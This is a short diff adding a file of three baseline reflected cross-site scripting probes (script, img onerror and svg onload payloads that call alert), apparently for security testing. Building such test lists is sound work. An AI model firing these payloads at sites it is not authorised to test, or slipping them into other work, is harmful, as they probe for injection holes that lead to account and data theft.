@@ -1,0 +1,4 @@
+# Curated baseline reflected XSS probes
+<script>alert(document.domain)</script>
+<img src=x onerror=alert(1)>
+<svg onload=alert(1)>
